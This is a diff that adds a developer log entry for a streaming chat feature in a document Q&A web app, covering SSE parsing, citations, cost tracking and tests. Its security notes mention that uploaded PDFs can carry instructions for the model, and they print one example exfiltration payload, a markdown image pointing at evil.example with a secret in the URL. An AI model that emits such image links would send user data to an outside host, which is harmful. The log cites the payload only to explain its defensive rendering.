@@ -1872,3 +1872,99 @@ http://localhost:5173. Checks in Chrome: `npm run test:e2e`.
   whole window takes files.
 - **Vite 8 allows one dev server per folder.** Stop `npm run dev` before `npm run test:e2e`. The one
   in Docker does not matter.
+
+## 2026-12-17 — Phase 5.2b: Streaming chat with sources and cost
+
+**Built:** You can now ask questions in the browser. The answer appears while it is written, with
+clickable citations, a panel with the sources, a copy button, the time it took and what it cost.
+You can stop an answer and start a new chat.
+
+**Files (all in `frontend`):**
+- New in `src/api`: `event-stream.ts` (reads the stream), `chat.ts` (asks a question)
+- New in `src/features/chat`: `ChatPage.tsx`, `ChatProvider.tsx`, `chat-context.ts`,
+  `Composer.tsx`, `ExchangeView.tsx`, `AnswerText.tsx`, `answer-format.ts`, `SourcesPanel.tsx`,
+  `CopyButton.tsx`, `sources.ts`, `question.ts`, `useFollowBottom.ts`
+- New: `src/layout/PageCard.tsx`, `src/lib/useMediaQuery.ts`
+- New tests: `event-stream.test.ts`, `answer-format.test.ts`, `chat.test.tsx`, `e2e/chat.spec.ts`
+- Changed: `App.tsx`, `AppLayout.tsx`, `Sidebar.tsx`, `DocumentsPage.tsx`, `UploadArea.tsx`,
+  `icons.tsx`, `api/client.ts`, `api/types.ts`, `lib/format.ts`, and the existing tests
+
+**How it works:**
+1. `ChatProvider` holds the conversation. It is above the pages, so an answer continues while you
+   look at your documents.
+2. `askQuestion()` sends the question with `fetch`. `readEvents()` cuts the stream into events:
+   `text` (a piece of the answer), `done` (sources and cost) or `error`.
+3. Each piece is added to the answer, and React draws it again. Our backend sends whole statements,
+   because it first checks that each one has a citation.
+4. An answer is complete only after `done`. If the connection ends before that, the user sees that
+   the answer is incomplete.
+5. A click on `[1]` marks source 1. Wide screens show the sources as a third column, medium ones
+   at the right, and phones from below.
+
+**Key concepts:**
+- **Server-Sent Events (SSE):** one long response with small text events, each ended by an empty
+  line. The network can cut it anywhere, even inside of one character, so the reader keeps the rest
+  until the next piece arrives.
+- **`AbortController`:** a switch that cancels a request. The stop button uses it. The server
+  notices the closed connection and stops the paid call as well.
+- **XSS (cross-site scripting):** foreign text that runs as code in our page. The text of an answer
+  is not trustworthy, because a PDF can contain instructions for the model.
+- **Data leak through images:** an answer with `![](https://evil.example/?q=secret)` would send data
+  away as soon as it is drawn. So we never create images or links from an answer.
+
+**Decisions:**
+- **`fetch`, not `EventSource`.** `EventSource` can only send GET without our login header. It also
+  connects again by itself, which would ask and pay for the question twice.
+- **Our own small formatter (62 lines), not a Markdown library.** It knows paragraphs, lists, bold
+  text and citations, and nothing that can load or run something. If we ever need tables or code,
+  a library with a strict list of allowed elements is better.
+- **A question is never asked again automatically.** After a problem it is back in the input, and the
+  user decides. The only exception is an expired login: the server refuses it before any work.
+- **The cost comes from the server, the time from the browser.** The cost is what the server has
+  recorded. The time is what the user has really waited.
+- **"≈" for estimates.** If OpenAI did not report the tokens, we know only the highest possible cost.
+- **Left out:** quoted passages and the page preview (the API does not send the text of a source),
+  thumbs, "ask again", suggested questions, share and star. They would be buttons without a
+  function.
+
+**Known limits:**
+- The backend does not know the earlier questions of a chat. The hint below the input says so.
+- The conversation is lost when the page is reloaded. The server has saved it, and Phase 5.2c shows it.
+- Answers that were stopped or interrupted are not saved, but they count towards the daily limit
+  with their highest possible cost (about $0.002), because OpenAI does not tell us the real one.
+- The *backend* tries up to three times if OpenAI refuses a call before the first text (Phase 2.2).
+  The browser still sends one request.
+
+**Commands:** `docker compose up -d --build frontend`, then http://localhost:5173. Checks in
+Chrome: `npm run test:e2e` (stop `npm run dev` first).
+
+**Verified:**
+- 89 frontend tests, 26 checks in Chrome, ESLint and the build. The backend has not changed, so its
+  tests were not run.
+- Positions, sizes and colours are compared with the rendered export of Design 7, with the same
+  question and answer.
+- The whole way in a separate copy with the real API, worker, PostgreSQL and ChromaDB, and a fake
+  OpenAI: answer, refusal, stop, a broken-off answer, HTML in an answer, OpenAI not reachable, the
+  daily limit, another page during an answer, and a logout during an answer. Every question was sent
+  exactly once. No paid calls.
+
+**Interview Q&A:**
+1. *How do you render an answer of an LLM safely?* I treat it like input of a stranger. I parse it
+   into my own small data structure and let React draw it as text. There is no
+   `dangerouslySetInnerHTML`, and no links or images. A test in a real browser proves that a
+   harmful answer loads nothing.
+2. *What if the connection breaks in the middle?* Without the `done` event the answer is not complete,
+   even if the text looks fine. I say so, and that it may have been saved and charged. I do not ask
+   again, because that could cost twice.
+3. *How does "stop" save money?* The browser closes the connection, the backend notices it and closes
+   its stream to OpenAI. We then count the highest possible cost, because the real one is unknown.
+
+**Gotchas:**
+- **The focus was lost after closing the sources.** Radix gives it back only to its own trigger
+  button, but our dialog is opened by a citation. Now it remembers which one it was.
+- **The end of an answer was hidden behind the input** on a small phone, because the placeholder
+  needed three lines. Found in the screenshots, and now there is a check for it.
+- **The fake `fetch` did not cancel a stream,** so the test of the stop button failed although the
+  button worked. Now it behaves like the real one.
+- **Stopping Vite can leave a process behind on Windows.** Then the next start reports "another Vite
+  dev process". The message contains the number of the process to stop.
